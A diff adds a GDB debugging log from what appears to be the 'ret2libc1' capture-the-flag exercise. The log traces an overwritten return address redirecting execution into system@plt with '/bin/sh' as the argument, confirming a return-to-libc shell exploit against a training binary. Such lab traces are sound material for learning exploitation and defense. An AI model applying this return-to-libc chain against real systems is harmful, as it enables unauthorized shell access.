@@ -1,0 +1,29 @@
+Breakpoint 1 at 0x8048689: file ret2libc1.c, line 30.
+warning: opening /proc/self/mem file failed: Permission denied (13)
+warning: opening /proc/PID/mem file for lwp 5623.5623 failed: Permission denied (13)
+
+This GDB supports auto-downloading debuginfo from the following URLs:
+  <https://debuginfod.ubuntu.com>
+Debuginfod has been disabled.
+To make this setting permanent, add 'set debuginfod enabled off' to .gdbinit.
+[Thread debugging using libthread_db enabled]
+Using host libthread_db library "/lib/x86_64-linux-gnu/libthread_db.so.1".
+RET2LIBC >_<
+
+Breakpoint 1, 0x08048689 in main () at ret2libc1.c:30
+warning: 30	ret2libc1.c: No such file or directory
+
+=== 1) main ret (0x8048689) ===
+eip=0x8048689 esp=0xffffc4fc ebp=0x42424242
+chain:
+0xffffc4fc:	0x08048460	0xdeadbeef	0x08048720	0xffffc500
+Temporary breakpoint 2 at 0x8048460
+
+Temporary breakpoint 2, 0x08048460 in system@plt ()
+
+=== 2) system@plt (0x8048460) ===
+eip=0x8048460 esp=0xffffc500
+stack at system entry (return addr, arg):
+0xffffc500:	0xdeadbeef	0x08048720	0xffffc500
+argument at [esp+4]:
+0x8048720:	"/bin/sh"
